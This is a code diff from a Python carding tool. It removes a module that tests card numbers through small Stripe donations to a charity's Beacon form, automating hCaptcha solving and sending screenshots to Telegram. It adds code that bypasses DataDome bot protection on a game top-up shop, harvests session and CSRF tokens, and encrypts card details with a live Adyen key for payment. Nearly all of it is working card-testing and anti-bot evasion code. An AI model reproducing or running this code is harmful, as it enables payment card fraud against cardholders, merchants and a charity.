-            "card[number]": cc, "card[cvc]": cvv,
-            "card[exp_month]": str(int(mm)), "card[exp_year]": str(yy),
-            "payment_user_agent": "stripe.js/39f32da95d; stripe-js-v3/39f32da95d; split-card-element",
-            "referrer": "https://nationalemergenciestrust.beaconforms.com",
-            "key": STRIPE_PK, "_stripe_account": STRIPE_ACCT,
-            "radar_options[hcaptcha_token]": self.session.hcaptcha_token,
-        }
+        fb = None
+    if not fb or fb["width"] < 40 or fb["height"] < 40:
+        return False
+    for ratio in (0.78, 0.5, 0.88):
+        y = fb["y"] + fb["height"] * ratio
+        sx = fb["x"] + 18
+        ex = fb["x"] + fb["width"] - 18
         try:
-            r = self.client.post(STRIPE_PM_URL, data=data)
-            if r.status_code == 200:
-                return r.json().get("id"), None
-            return None, f"HTTP {r.status_code}: {r.text[:200]}"
-        except Exception as e:
-            return None, str(e)[:200]
-
-    def _post_charge(self, pm_id: str):
-        body = {
-            "charge_details": {"provider": "stripe",
-                "payment_gateway_id": self.session.gateway_id,
-                "payment_method_id": pm_id},
-            "id": self.session.submission_id,
-            "token": self.session.jwt,
-            "person": self.session.person,
-            "donation_payment": self.session.donation,
-            "donation_subscription": None,
-            "hcaptcha_token": self.session.hcaptcha_token,
-            "is_embedded_form": False,
-            "fingerprint": self.session.fingerprint,
-        }
-        headers = {
-            "content-type": "application/json",
-            "accept": "application/json, text/plain, */*",
-            "origin": "https://nationalemergenciestrust.beaconforms.com",
-            "referer": "https://nationalemergenciestrust.beaconforms.com/",
-        }
-        try:
-            r = self.client.post(BEACON_PORTAL_URL, json=body, headers=headers)
-            return r.status_code, r.text
-        except Exception as e:
-            return 0, str(e)[:200]
-
-    def check_card(self, card_input: str) -> dict:
-        parts = card_input.replace("/", "|").split("|")
-        if len(parts) < 4:
-            return {"status": "ERROR", "message": "INVALID_FORMAT", "card": card_input}
-        cc, mm, yy, cvv = (p.strip() for p in parts[:4])
-        if len(yy) == 2:
-            yy = "20" + yy
-        t0 = time.time()
-        if not self.session.jwt_valid():
-            return {"status": "ERROR", "message": "SESSION_EXPIRED_JWT", "card": card_input,
-                    "elapsed": round(time.time() - t0, 2)}
-        if not self.session.captcha_valid():
-            return {"status": "ERROR", "message": "SESSION_EXPIRED_CAPTCHA", "card": card_input,
-                    "elapsed": round(time.time() - t0, 2)}
-        pm, err = self._tokenize_stripe(cc, mm, yy, cvv)
-        if not pm:
-            return {"status": "ERROR", "message": f"TOKENIZE_FAIL: {err}",
-                    "card": card_input, "elapsed": round(time.time() - t0, 2)}
-        sc, body = self._post_charge(pm)
-        result = classify_beacon(sc, body)
-        result["card"] = card_input
-        result["elapsed"] = round(time.time() - t0, 2)
-        result["pm_id"] = pm
-        return result
-
-
-# ═══════════════════ SESSION BUILDER ═══════════════════
-class BeaconSessionBuilder:
-    def __init__(self, debug=True, proxy=None, headless=True,
-                 person=None, donation=None):
-        self.debug = debug
-        self.proxy = proxy
-        self.headless = headless
-        self.person = person or DEFAULT_PERSON
-        self.donation = donation or DEFAULT_DONATION
-
-    def _log(self, m):
-        if self.debug:
-            print(f"[BEACON-BUILD] {m}", flush=True)
-
-    async def _shot(self, page, name):
-        try:
-            os.makedirs(SCREENSHOT_DIR, exist_ok=True)
-            path = os.path.join(SCREENSHOT_DIR, f"{name}_{int(time.time())}.png")
-            await page.screenshot(path=path, full_page=True)
-            self._log(f"screenshot → {path}")
-            await tg_send_photo(path, caption=f"Beacon: {os.path.basename(path)}")
-            return path
-        except Exception as e:
-            self._log(f"screenshot fail: {e}")
-            return None
-
-    async def _dump_page_to_tg(self, page, tag="dump"):
-        try:
-            data = await page.evaluate("""() => {
-                const r = {};
-                r.url = location.href;
-                r.title = document.title;
-                r.buttons = [...document.querySelectorAll('button, [role="button"]')].map((b, i) => ({
-                    i, text: (b.innerText||'').trim().slice(0,80),
-                    visible: b.offsetParent !== null,
-                }));
-                r.inputs = [...document.querySelectorAll('input, textarea, select')].map((el, i) => ({
-                    i, tag: el.tagName.toLowerCase(), type: el.type || null,
-                    name: el.name || null, id: el.id || null,
-                    placeholder: el.placeholder || null,
-                    aria: el.getAttribute('aria-label'),
-                    visible: el.offsetParent !== null,
-                }));
-                r.iframes = [...document.querySelectorAll('iframe')].map((f, i) => ({
-                    i, src: (f.src||'').slice(0,150), name: f.name||null,
-                    title: f.title||null, visible: f.offsetParent !== null,
-                }));
-                return r;
-            }""")
-            os.makedirs(SCREENSHOT_DIR, exist_ok=True)
-            path = os.path.join(SCREENSHOT_DIR, f"{tag}_{int(time.time())}.json")
-            with open(path, "w") as f:
-                json.dump(data, f, indent=2, ensure_ascii=False)
-            await tg_send_document(path, caption=f"Beacon {tag}")
-            self._log(f"dumped page → {path}")
-            return path
-        except Exception as e:
-            self._log(f"dump_page fail: {e}")
-            return None
-
-    def _collect_frames(self, page):
-        all_f = list(page.frames)
-        try:
-            for f in list(page.frames):
-                if hasattr(f, "child_frames"):
-                    for cf in f.child_frames:
-                        if cf not in all_f:
-                            all_f.append(cf)
+            _human_drag(page, sx, y, ex, y)
+            return True
         except Exception:
-            pass
-        return all_f
+            continue
+    return False
 
-    async def build(self, dummy_card: str = DUMMY_CARD) -> BeaconSession:
-        if not HAS_PLAYWRIGHT:
-            raise RuntimeError("playwright not installed")
 
-        captured = {"jwt": None, "submission_id": None,
-                    "hcaptcha_token": None, "fingerprint": None}
-        portal_requests = []
-        portal_responses = []
+def _interact_with_challenge(page):
+    frames = []
+    try:
+        frames = list(page.frames)
+    except Exception:
+        pass
+    for fr in frames:
+        try:
+            if _solve_frame(page, fr):
+                return True
+        except Exception:
+            continue
+    for fr in frames:
+        try:
+            if fr != page.main_frame and _generic_drag_frame(page, fr):
+                return True
+        except Exception:
+            continue
+    try:
+        vp = page.viewport_size or {"width": 360, "height": 806}
+        _human_click(page, vp["width"] / 2, vp["height"] / 2)
+        return True
+    except Exception:
+        return False
 
-        async with async_playwright() as pw:
-            launch_args = [
-                "--no-sandbox", "--disable-setuid-sandbox", "--disable-dev-shm-usage",
-                "--disable-gpu", "--disable-blink-features=AutomationControlled",
-                "--window-size=430,932",
-            ]
-            proxy_cfg = None
-            if self.proxy:
-                launch_args.append(f"--proxy-server={self.proxy}")
-                proxy_cfg = {"server": self.proxy}
-            browser = await pw.chromium.launch(headless=self.headless, args=launch_args)
+
+def _wait_for_new_dd_cookie(ctx, old, seconds=8):
+    end = time.time() + seconds
+    while time.time() < end:
+        cur = _dd_cookie_from_ctx(ctx)
+        if cur and cur != old:
+            return cur
+        time.sleep(0.4)
+    return None
+
+
+def browser_solve_challenge(challenge_url, headless=True):
+    """Open the DataDome challenge page in a real browser, solve it, return the datadome cookie."""
+    sp = _load_playwright()
+    if not sp:
+        return None
+
+    log(f"{C.C}[*] Opening DataDome challenge in browser...{C.X}")
+    cookie = None
+    try:
+        with sp() as p:
+            browser, ctx = _new_browser(p, headless)
+            page = ctx.new_page()
+            old = _dd_cookie_from_ctx(ctx)
+
             try:
-                ctx_kwargs = dict(
-                    user_agent=(
-                        "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
-                        "(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36"
-                    ),
-                    viewport={"width": 430, "height": 932},
-                    locale="en-US", timezone_id="America/New_York",
-                    is_mobile=True, has_touch=True, device_scale_factor=2,
-                )
-                if proxy_cfg:
-                    ctx_kwargs["proxy"] = proxy_cfg
-                ctx = await browser.new_context(**ctx_kwargs)
-                await ctx.add_init_script("""
-                    Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
-                    Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
-                    Object.defineProperty(navigator, 'languages', {get: () => ['en-US','en']});
-                """)
-                page = await ctx.new_page()
+                page.goto(challenge_url, wait_until="domcontentloaded", timeout=60000)
+            except Exception as e:
+                log(f"{C.Y}   challenge page load: {e}{C.X}")
+            time.sleep(random.uniform(2.0, 3.5))
 
-                async def on_request(req):
-                    url = req.url
-                    if "portal.beaconproducts.co.uk" in url and "/form/" in url and req.method == "POST":
-                        try:
-                            pd = req.post_data
-                            if pd:
-                                portal_requests.append(pd)
-                                j = json.loads(pd)
-                                captured["jwt"] = j.get("token")
-                                captured["submission_id"] = j.get("id")
-                                captured["hcaptcha_token"] = j.get("hcaptcha_token")
-                                captured["fingerprint"] = j.get("fingerprint")
-                                self._log(f"✓ captured /portal POST: sub={captured['submission_id']}")
-                        except Exception as e:
-                            self._log(f"portal parse err: {e}")
-
-                async def on_response(resp):
-                    try:
-                        if "portal.beaconproducts.co.uk" in resp.url and "/form/" in resp.url:
-                            body = await resp.text()
-                            portal_responses.append({"status": resp.status, "body": body})
-                            self._log(f"✓ /portal RESPONSE: status={resp.status} body={body[:200]}")
-                    except Exception as e:
-                        self._log(f"resp parse err: {e}")
-
-                page.on("request", on_request)
-                page.on("response", on_response)
-
-                await page.goto(BEACON_FORM_URL, wait_until="domcontentloaded", timeout=60000)
-                await page.wait_for_timeout(4000)
-                self._log("page loaded")
-
-                async def click_text(text, timeout=6000):
-                    try:
-                        btn = page.locator(f'button:has-text("{text}")').first
-                        if await btn.count() > 0:
-                            await btn.scroll_into_view_if_needed()
-                            await page.wait_for_timeout(200)
-                            await btn.click(timeout=timeout)
-                            self._log(f"clicked '{text}'")
-                            return True
-                    except Exception as e:
-                        self._log(f"click_text '{text}' fail: {e}")
-                    return False
-
-                async def fill_by_label(label_text, value):
-                    if not value:
-                        return False
-                    for sel in [f'input[aria-label*="{label_text}" i]',
-                                f'input[placeholder*="{label_text}" i]']:
-                        try:
-                            loc = page.locator(sel).first
-                            if await loc.count() > 0:
-                                await loc.scroll_into_view_if_needed()
-                                await loc.click()
-                                await page.wait_for_timeout(100)
-                                await loc.fill("")
-                                await loc.type(value, delay=30)
-                                self._log(f"filled '{label_text}' = {value}")
-                                return True
-                        except Exception:
-                            continue
-                    try:
-                        lbl = page.locator(f'label:has-text("{label_text}")').first
-                        if await lbl.count() > 0:
-                            inp = lbl.locator('xpath=following::input[1]').first
-                            if await inp.count() > 0:
-                                await inp.scroll_into_view_if_needed()
-                                await inp.click()
-                                await page.wait_for_timeout(100)
-                                await inp.fill("")
-                                await inp.type(value, delay=30)
-                                self._log(f"filled '{label_text}' = {value}")
-                                return True
-                    except Exception:
-                        pass
-                    return False
-
-                async def select_mui_dropdown(label_text, option_text):
-                    try:
-                        opened = False
-                        for role in ["combobox", "button", "listbox"]:
-                            try:
-                                cands = page.locator(f'div[role="{role}"]')
-                                cnt = await cands.count()
-                                for i in range(cnt):
-                                    c = cands.nth(i)
-                                    try:
-                                        parent = c.locator(
-                                            f'xpath=ancestor::div[contains(@class,"MuiFormControl")][.//label[contains(text(),"{label_text}")]]'
-                                        ).first
-                                        if await parent.count() > 0:
-                                            await c.scroll_into_view_if_needed()
-                                            await c.click()
-                                            await page.wait_for_timeout(500)
-                                            opened = True
-                                            break
-                                    except Exception:
-                                        continue
-                                if opened:
-                                    break
-                            except Exception:
-                                continue
-                        if not opened:
-                            return False
-                        for opt_sel in [
-                            f'li[role="option"]:has-text("{option_text}")',
-                            f'div[role="option"]:has-text("{option_text}")',
-                            f'li:has-text("{option_text}")',
-                        ]:
-                            try:
-                                opt = page.locator(opt_sel).first
-                                if await opt.count() > 0:
-                                    await opt.scroll_into_view_if_needed()
-                                    await opt.click()
-                                    await page.wait_for_timeout(300)
-                                    self._log(f"selected '{option_text}'")
-                                    return True
-                            except Exception:
-                                continue
-                        return False
-                    except Exception as e:
-                        self._log(f"select_mui_dropdown err: {e}")
-                        return False
-
-                async def find_stripe_frames():
-                    card_frame = exp_frame = cvc_frame = None
-                    for f in self._collect_frames(page):
-                        fu = (f.url or "")
-                        if "js.stripe.com" not in fu:
-                            continue
-                        try:
-                            if card_frame is None and await f.locator(
-                                'input[name="cardnumber"], input[name="cardNumber"], input[autocomplete="cc-number"]'
-                            ).count() > 0:
-                                card_frame = f
-                                continue
-                            if exp_frame is None and await f.locator(
-                                'input[name="exp-date"], input[name="expDate"], input[autocomplete="cc-exp"]'
-                            ).count() > 0:
-                                exp_frame = f
-                                continue
-                            if cvc_frame is None and await f.locator(
-                                'input[name="cvc"], input[name="cvv"], input[autocomplete="cc-csc"]'
-                            ).count() > 0:
-                                cvc_frame = f
-                                continue
-                        except Exception:
-                            continue
-                    return card_frame, exp_frame, cvc_frame
-
-                # 1. SINGLE
-                await click_text("SINGLE")
-                await page.wait_for_timeout(800)
-
-                # 2. OTHER + amount
-                await click_text("OTHER")
-                await page.wait_for_timeout(800)
+            for attempt in range(1, 4):
                 try:
-                    amt = page.locator('input[placeholder*="Enter your own amount" i]').first
-                    if await amt.count() > 0:
-                        await amt.scroll_into_view_if_needed()
-                        await amt.click()
-                        await amt.fill("")
-                        await amt.type("1.00", delay=40)
-                        self._log("amount = 1.00")
-                except Exception as e:
-                    self._log(f"amount err: {e}")
-                await page.wait_for_timeout(500)
-
-                # 3. name + email
-                first = self.person["name"]["first"]
-                last = self.person["name"]["last"]
-                email = self.person["emails"][0]["email"]
-                await fill_by_label("First name", first)
-                await fill_by_label("Last name", last)
-                await fill_by_label("Email address", email)
-                await page.wait_for_timeout(600)
-
-                # 4. fees checkbox
-                try:
-                    fees_cb = page.locator('input[type="checkbox"]').nth(8)
-                    if await fees_cb.count() > 0:
-                        if not await fees_cb.is_checked():
-                            await fees_cb.click()
-                            self._log("fees enabled")
-                except Exception as e:
-                    self._log(f"fees err: {e}")
-
-                # 5. CREDIT / DEBIT CARD
-                await click_text("CREDIT / DEBIT CARD")
-                await page.wait_for_timeout(3000)
-
-                # 6. Stripe iframes
-                card_frame = exp_frame = cvc_frame = None
-                for attempt in range(60):
-                    card_frame, exp_frame, cvc_frame = await find_stripe_frames()
-                    if card_frame and exp_frame and cvc_frame:
-                        break
-                    if attempt == 20:
-                        self._log(f"waiting stripe frames: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
-                    await page.wait_for_timeout(500)
-
-                if not (card_frame and exp_frame and cvc_frame):
-                    await self._shot(page, "no_stripe_frames_final")
-                    await self._dump_page_to_tg(page, "no_stripe_frames")
-                    raise RuntimeError("Stripe iframes not found after 30s")
-
-                self._log("✓ Stripe iframes found")
-
-                # 7. type card
-                dummy_parts = dummy_card.split("|")
-                cc, mm, yy, cvv = dummy_parts[0], dummy_parts[1], dummy_parts[2][-2:], dummy_parts[3]
-
-                async def type_card_field(frame, selectors, value):
-                    for sel in selectors:
-                        try:
-                            loc = frame.locator(sel).first
-                            if await loc.count() > 0:
-                                await loc.click()
-                                await page.wait_for_timeout(150)
-                                await page.keyboard.press("Control+A")
-                                await page.keyboard.press("Delete")
-                                await page.wait_for_timeout(100)
-                                await page.keyboard.type(value, delay=50)
-                                await page.keyboard.press("Tab")
-                                await page.wait_for_timeout(200)
-                                return True
-                        except Exception:
-                            continue
-                    return False
-
-                await type_card_field(card_frame,
-                    ['input[name="cardnumber"]', 'input[name="cardNumber"]',
-                     'input[autocomplete="cc-number"]', 'input'], cc)
-                await type_card_field(exp_frame,
-                    ['input[name="exp-date"]', 'input[name="expDate"]',
-                     'input[autocomplete="cc-exp"]', 'input'], f"{mm}/{yy}")
-                await type_card_field(cvc_frame,
-                    ['input[name="cvc"]', 'input[name="cvv"]',
-                     'input[autocomplete="cc-csc"]', 'input'], cvv)
-                await page.wait_for_timeout(800)
-                self._log("✓ card typed")
-
-                # 8. address
-                addr = self.person["address"][0]
-                await fill_by_label("Address line one", addr["address_line_one"])
-                await fill_by_label("Address line two", addr.get("address_line_two", ""))
-                await fill_by_label("Address line three", addr.get("address_line_three", ""))
-                await fill_by_label("City", addr["city"])
-                await fill_by_label("Postcode", addr["postal_code"])
-
-                # 9. Country + State
-                await select_mui_dropdown("Country", "United States")
-                await select_mui_dropdown("State", "California")
-
-                # 10. Do not contact
-                try:
-                    all_cbs = page.locator('input[type="checkbox"]')
-                    cb_count = await all_cbs.count()
-                    if cb_count > 0:
-                        last_cb = all_cbs.nth(cb_count - 1)
-                        if await last_cb.count() > 0:
-                            try:
-                                checked = await last_cb.is_checked()
-                            except Exception:
-                                checked = False
-                            if not checked:
-                                await last_cb.scroll_into_view_if_needed()
-                                try:
-                                    await last_cb.click(force=True)
-                                except Exception:
-                                    await last_cb.click()
-                                self._log("Do not contact clicked")
-                except Exception as e:
-                    self._log(f"DNC err: {e}")
-
-                await page.wait_for_timeout(800)
-
-                # 11. Submit
-                await click_text("COMPLETE MY DONATION")
-                self._log("submitted, waiting for /portal or hCaptcha...")
-
-                # 12. حل hCaptcha لو ظهر
-                for cap_attempt in range(3):
-                    await page.wait_for_timeout(2000)
-                    if captured["jwt"]:
-                        break
-                    try:
-                        challenge_frame = await _challenge_frame(page)
-                    except Exception:
-                        challenge_frame = None
-                    if challenge_frame is not None:
-                        self._log(f"[captcha attempt {cap_attempt+1}] hCaptcha challenge detected")
-                        solved = await solve_hcaptcha_async(page, max_rounds=5, auto_open=True)
-                        if solved:
-                            self._log("hCaptcha solved, re-clicking submit...")
-                            await click_text("COMPLETE MY DONATION")
-                            await page.wait_for_timeout(2000)
-                        else:
-                            self._log("hCaptcha failed, retrying after delay...")
-                            await page.wait_for_timeout(3000)
-                    else:
-                        if captured["jwt"]:
-                            break
-                        await page.wait_for_timeout(1000)
-
-                # 13. انتظر /portal — 9 دقايق
-                max_wait = 9 * 60
-                waited = 0
-                shot_at = {60, 180, 360, 500}
-                shot_taken = set()
-                while waited < max_wait:
-                    await page.wait_for_timeout(1000)
-                    waited += 1
-                    if captured["jwt"] and captured["submission_id"]:
-                        self._log(f"✓ /portal captured after {waited}s")
-                        break
-                    if waited in shot_at and waited not in shot_taken:
-                        await self._shot(page, f"wait_{waited}s")
-                        shot_taken.add(waited)
-                    if waited % 60 == 0 and not captured["jwt"]:
-                        try:
-                            cf = await _challenge_frame(page)
-                        except Exception:
-                            cf = None
-                        if cf is not None:
-                            self._log(f"hCaptcha reappeared at {waited}s, solving...")
-                            await solve_hcaptcha_async(page, max_rounds=3, auto_open=True)
-                            await click_text("COMPLETE MY DONATION")
-                    if waited % 60 == 0:
-                        self._log(f"still waiting {waited}s / {max_wait}s")
-
-                # 14. انتظر response — 9 دقايق
-                if captured["jwt"] and not portal_responses:
-                    self._log("waiting for /portal response (up to 9 min)...")
-                    for i in range(540):
-                        await page.wait_for_timeout(1000)
-                        if portal_responses:
-                            break
-                        if i % 60 == 0 and i > 0:
-                            self._log(f"response wait: {i}s")
-                    if not portal_responses:
-                        await self._shot(page, "no_response_after_9min")
-
-                if not captured["jwt"]:
-                    await self._shot(page, "no_portal_request")
-                    await self._dump_page_to_tg(page, "no_portal_request")
-
-            finally:
-                try:
-                    await browser.close()
+                    _interact_with_challenge(page)
                 except Exception:
                     pass
+                cookie = _wait_for_new_dd_cookie(ctx, old, seconds=8)
+                if cookie:
+                    break
+                log(f"{C.Y}   challenge not solved yet, retry {attempt}/3...{C.X}")
+                try:
+                    page.reload(wait_until="domcontentloaded", timeout=30000)
+                except Exception:
+                    pass
+                time.sleep(random.uniform(1.5, 3.0))
 
-        if not captured["jwt"] and portal_requests:
+            if cookie:
+                log(f"{C.G}✅ DataDome challenge solved.{C.X}")
+            else:
+                log(f"{C.R}❌ DataDome challenge not solved.{C.X}")
+
             try:
-                j = json.loads(portal_requests[0])
-                captured["jwt"] = j.get("token")
-                captured["submission_id"] = j.get("id")
-                captured["hcaptcha_token"] = j.get("hcaptcha_token")
-                captured["fingerprint"] = j.get("fingerprint")
+                browser.close()
+            except Exception:
+                pass
+    except Exception as e:
+        log(f"{C.Y}   browser_solve_challenge error: {e}{C.X}")
+    return cookie
+
+
+def browser_login(player_id, headless=True):
+    """Whole login inside a real browser context. Returns (nickname, cookies_list)."""
+    sp = _load_playwright()
+    if not sp:
+        return None, None
+
+    log(f"{C.C}[*] Browser login: opening shop2game.com ...{C.X}")
+    nickname = None
+    cookies_list = []
+
+    try:
+        with sp() as p:
+            browser, ctx = _new_browser(p, headless)
+            page = ctx.new_page()
+            old = _dd_cookie_from_ctx(ctx)
+
+            try:
+                page.goto(HOME_URL, wait_until="domcontentloaded", timeout=60000)
+            except Exception as e:
+                log(f"{C.Y}   page load: {e}{C.X}")
+            time.sleep(3)
+
+            for _ in range(3):
+                if _dd_cookie_from_ctx(ctx) != old:
+                    break
+                try:
+                    _interact_with_challenge(page)
+                except Exception:
+                    pass
+                time.sleep(3)
+
+            payload = {"app_id": 100067, "login_id": player_id}
+
+            for attempt in range(1, 4):
+                try:
+                    r = ctx.request.post(LOGIN_URL, data=payload, timeout=30000)
+                except Exception as e:
+                    log(f"{C.R}   browser request error: {e}{C.X}")
+                    break
+
+                body = r.text()
+                log(f"   [browser login] HTTP {r.status} | {body[:250]}")
+
+                if r.status == 200:
+                    try:
+                        nickname = r.json().get("nickname", "Unknown")
+                    except Exception:
+                        nickname = "Unknown"
+                    break
+
+                data = {}
+                try:
+                    data = r.json()
+                except Exception:
+                    pass
+                cap_url = data.get("url", "") if isinstance(data, dict) else ""
+                if cap_url:
+                    try:
+                        page.goto(cap_url, wait_until="domcontentloaded", timeout=60000)
+                    except Exception:
+                        pass
+                    time.sleep(3)
+                    for _ in range(3):
+                        try:
+                            _interact_with_challenge(page)
+                        except Exception:
+                            pass
+                        time.sleep(3)
+
+            try:
+                cookies_list = ctx.cookies()
             except Exception:
                 pass
 
-        if not captured["jwt"]:
-            raise RuntimeError(
-                "Beacon session build failed: no /portal request captured. "
-                "Check screenshots + dump JSON on Telegram."
-            )
-
-        session = BeaconSession(
-            jwt=captured["jwt"],
-            submission_id=captured["submission_id"],
-            hcaptcha_token=captured["hcaptcha_token"],
-            fingerprint=captured["fingerprint"],
-            person=self.person,
-            donation=self.donation,
-        )
-        self._log(f"✓ session built: sub={session.submission_id}, exp={session.jwt_exp}")
-
-        if portal_responses:
-            resp = portal_responses[-1]
-            self._log(f"portal response: status={resp['status']} body={resp['body'][:300]}")
-
-        return session
-
-
-# ═══════════════════ SESSION MANAGER ═══════════════════
-class SessionManager:
-    def __init__(self, session_file=SESSION_FILE, debug=True, proxy=None):
-        self.file = session_file
-        self.debug = debug
-        self.proxy = proxy
-        self.session: BeaconSession | None = None
-        self._load()
-
-    def _load(self):
-        if os.path.exists(self.file):
             try:
-                d = json.load(open(self.file))
-                s = BeaconSession.from_dict(d)
-                if s.jwt_valid() and s.captcha_valid():
-                    self.session = s
-                    print(f"[J] loaded session: sub={s.submission_id}, exp={s.jwt_exp}")
-            except Exception as e:
-                if self.debug:
-                    print(f"[J] load session fail: {e}")
-
-    def _save(self):
-        if self.session:
-            with open(self.file, "w") as f:
-                json.dump(self.session.to_dict(), f, indent=2)
-
-    def is_valid(self) -> bool:
-        return bool(self.session and self.session.jwt_valid() and self.session.captcha_valid())
-
-    async def ensure(self, force_rebuild=False) -> BeaconSession:
-        if not force_rebuild and self.is_valid():
-            return self.session
-        builder = BeaconSessionBuilder(debug=self.debug, proxy=self.proxy)
-        self.session = await builder.build()
-        self._save()
-        return self.session
-
-    def invalidate(self):
-        self.session = None
-        try:
-            if os.path.exists(self.file):
-                os.remove(self.file)
-        except Exception:
-            pass
-
-
-# ═══════════════════ TOP-LEVEL API ═══════════════════
-async def beacon_check_card(card_input: str, manager: SessionManager,
-                            proxy: str = None) -> dict:
-    try:
-        session = await manager.ensure()
+                browser.close()
+            except Exception:
+                pass
     except Exception as e:
-        return {"status": "ERROR", "message": f"SESSION_BUILD_FAIL: {e}",
-                "card": card_input, "elapsed": 0}
-    checker = BeaconChecker(session, proxy=proxy)
-    result = checker.check_card(card_input)
-    if result.get("message") in ("SESSION_EXPIRED_JWT", "SESSION_EXPIRED_CAPTCHA"):
-        manager.invalidate()
+        log(f"{C.Y}   browser_login error: {e}{C.X}")
+
+    if nickname:
+        log(f"{C.G}✅ Browser login OK — {nickname}{C.X}")
+        return nickname, cookies_list
+    log(f"{C.R}❌ Browser login failed.{C.X}")
+    return None, None
+
+
+# ============================================================
+#  Requests session / login
+# ============================================================
+def new_requests_session():
+    s = requests.Session()
+    s.headers.update({
+        "User-Agent": UA,
+        "Accept": "application/json, text/plain, */*",
+        "Accept-Language": "ar-US,ar;q=0.9,en-US;q=0.8,en;q=0.7",
+        "Origin": "https://shop2game.com",
+        "Referer": "https://shop2game.com/",
+    })
+    return s
+
+
+def login(session, player_id, headless=True):
+    payload = {"app_id": 100067, "login_id": player_id}
+
+    for attempt in range(1, 4):
+        log(f"{C.C}[*] Logging in with Player ID: {player_id} (try {attempt}/3)...{C.X}")
         try:
-            session = await manager.ensure(force_rebuild=True)
-            checker = BeaconChecker(session, proxy=proxy)
-            result = checker.check_card(card_input)
+            resp = session.post(LOGIN_URL, json=payload, timeout=20)
+        except requests.RequestException as e:
+            log(f"{C.R}   request error: {e}{C.X}")
+            return None
+
+        log(f"   HTTP {resp.status_code} | {resp.text[:250]}")
+
+        if resp.status_code == 200:
+            try:
+                data = resp.json()
+            except ValueError:
+                data = {}
+            nickname = data.get("nickname") or data.get("name") or "Unknown"
+            log(f"{C.G}✅ Login Successful!{C.X}")
+            log(f"{C.B}   🎮 Nickname: {nickname}{C.X}")
+            return nickname
+
+        if resp.status_code == 403:
+            data = {}
+            try:
+                data = resp.json()
+            except ValueError:
+                pass
+            cap_url = ""
+            if isinstance(data, dict):
+                cap_url = data.get("url") or data.get("captcha_url") or ""
+            if not cap_url:
+                cap_url = "https://dd.garena.com/js?t=fe"
+            log(f"{C.Y}[*] DataDome challenge required — solving in browser...{C.X}")
+            cookie = browser_solve_challenge(cap_url, headless)
+            if cookie:
+                session.cookies.set("datadome", cookie, domain=".shop2game.com")
+                log(f"{C.G}   datadome cookie applied to session.{C.X}")
+                time.sleep(random.uniform(1.0, 2.0))
+                continue
+            break
+
+        break
+
+    log(f"{C.Y}[!] Switching to full browser login...{C.X}")
+    nickname, cookies_list = browser_login(player_id, headless)
+    if nickname:
+        for c in cookies_list or []:
+            try:
+                session.cookies.set(
+                    c["name"], c["value"],
+                    domain=c.get("domain") or ".shop2game.com",
+                    path=c.get("path") or "/")
+            except Exception:
+                pass
+        try:
+            r = session.post(LOGIN_URL, json=payload, timeout=20)
+            log(f"   verify HTTP {r.status_code} | {r.text[:200]}")
+        except requests.RequestException:
+            pass
+        return nickname
+
+    log(f"{C.R}❌ Login failed.{C.X}")
+    return None
+
+
+def extract_session_data(session):
+    log(f"{C.C}[*] Extracting session data...{C.X}")
+    try:
+        session.get(BUY_URL, timeout=20)
+    except requests.RequestException as e:
+        log(f"{C.Y}   buy page error: {e}{C.X}")
+
+    csrf_token = session.cookies.get("__csrf__", "")
+    mspid2 = session.cookies.get("mspid2", "")
+
+    if not csrf_token:
+        try:
+            r = session.post(PREFLIGHT_URL, headers={
+                "User-Agent": UA,
+                "Accept": "application/json, text/plain, */*",
+                "Content-Length": "0",
+                "Origin": "https://shop2game.com",
+                "Referer": BUY_URL,
+            }, timeout=20)
+            log(f"   preflight HTTP {r.status_code}")
+        except requests.RequestException as e:
+            log(f"{C.Y}   preflight error: {e}{C.X}")
+        csrf_token = session.cookies.get("__csrf__", "")
+
+    log(f"   CSRF: {csrf_token[:20] if csrf_token else 'NOT FOUND'}...")
+    log(f"   MSPID2: {mspid2[:20] if mspid2 else 'NOT FOUND'}...")
+    return csrf_token, mspid2
+
+
+def init_session(player_id, headless=True):
+    session = new_requests_session()
+
+    log(f"\n{C.C}[*] Initializing session...{C.X}")
+    try:
+        session.get(HOME_URL, timeout=20)
+    except requests.RequestException as e:
+        log(f"{C.Y}   homepage error: {e}{C.X}")
+
+    nickname = login(session, player_id, headless)
+    if not nickname:
+        return None, None, None, None
+
+    csrf_token, mspid2 = extract_session_data(session)
+    if not csrf_token:
+        log(f"{C.R}❌ No CSRF token — session invalid.{C.X}")
+        return None, None, None, None
+
+    return session, nickname, csrf_token, mspid2
+
+
+# ============================================================
+#  Payment
+# ============================================================
+def encrypt_via_api(card_number, expiry_month, expiry_year, cvv):
+    log(f"{C.C}[*] Encrypting card via API...{C.X}")
+    payload = {
+        "card": f"{card_number}|{expiry_month}|20{expiry_year}|{cvv}",
+        "adyenKey": RSA_KEY,
+        "version": "5.5.1",
+        "origin": "https://shop2game.com",
+        "originKey": "live_TUYR74PZVVD33JUWRBLFYPLWKESDYKBM",
+    }
+    for attempt in range(1, 3):
+        try:
+            resp = requests.post(API_ENCRYPT_URL, json=payload, timeout=20)
+            if resp.status_code == 200:
+                data = resp.json()
+                if data.get("success"):
+                    log(f"{C.G}✅ Encryption OK!{C.X}")
+                    return data
+            log(f"{C.R}    API failed: {resp.status_code} {resp.text[:160]}{C.X}")
         except Exception as e:
-            return {"status": "ERROR", "message": f"SESSION_REBUILD_FAIL: {e}",
-                    "card": card_input, "elapsed": 0}
-    return result
+            log(f"{C.R}    API error: {e}{C.X}")
+        time.sleep(2)
+    return None
 
 
-# ═══════════════════ CLI ═══════════════════
-async def _cli():
-    ap = argparse.ArgumentParser()
-    ap.add_argument("--card", help="num|mm|yy|cvv")
-    ap.add_argument("--build", action="store_true")
-    ap.add_argument("--debug", action="store_true")
-    ap.add_argument("--proxy", default=None)
-    ap.add_argument("--fresh", action="store_true")
+def get_captcha_image(session, key=None):
+    key = key or str(uuid.uuid4())
+    url = CAPTCHA_IMG_URL.format(key)
+    try:
+        r = session.get(url, headers={
+            "User-Agent": UA,
+            "Accept": "image/*,*/*;q=0.8",
+            "Referer": "https://shop2game.com/",
+        }, timeout=15)
+
+        if r.status_code == 200 and len(r.content) > 300:
+            head = r.content[:4]
+            if head[:2] == b'\xff\xd8' or head[:4] == b'\x89PNG':
+                log(f"{C.G}✅ Captcha image fetched ({len(r.content)} bytes){C.X}")
+                try:
